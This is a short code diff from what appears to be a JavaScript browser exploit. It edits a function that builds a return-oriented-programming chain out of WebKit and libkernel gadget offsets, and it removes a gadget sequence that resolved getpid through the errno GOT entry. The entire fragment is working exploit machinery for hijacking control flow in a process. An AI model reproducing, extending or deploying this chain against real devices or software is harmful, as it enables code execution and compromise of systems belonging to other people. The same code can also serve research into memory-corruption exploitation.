@@ -12,7 +12,6 @@ const ROP_REQUIRED_OFFSETS = [
   'lk_notify',
   'add_rax_rcx_ret',
   'push_rax_ret',
-  'lk_getpid',
   'wk_pop_rax_ret',
   'wk_pop_r14_ret',
   'wk_leave_ret',
@@ -40,16 +39,6 @@ function buildRopQwords(moduleBase, chunkBase, requestAddr) {
   P(G(OFFSETS.wk_pop_rax_ret));
   P(0n);
   P(G(OFFSETS.wk_ret));
-  P(G(OFFSETS.wk_pop_rdi_ret));
-  P(G(OFFSETS.wk_errno_got));
-  P(G(OFFSETS.wk_load_rax_rdi_ret));
-  P(G(OFFSETS.wk_pop_rcx_ret));
-  P(BigInt(OFFSETS.lk_getpid) - BigInt(OFFSETS.lk_errno));
-  P(G(OFFSETS.add_rax_rcx_ret));
-  P(G(OFFSETS.push_rax_ret));
-  P(G(OFFSETS.wk_pop_rdi_ret));
-  P(U + BigInt(LAYOUT.objects.r1));
-  P(G(OFFSETS.wk_store_rax_ret));
   P(G(OFFSETS.wk_pop_rdi_ret));
   P(G(OFFSETS.wk_errno_got));
   P(G(OFFSETS.wk_load_rax_rdi_ret));
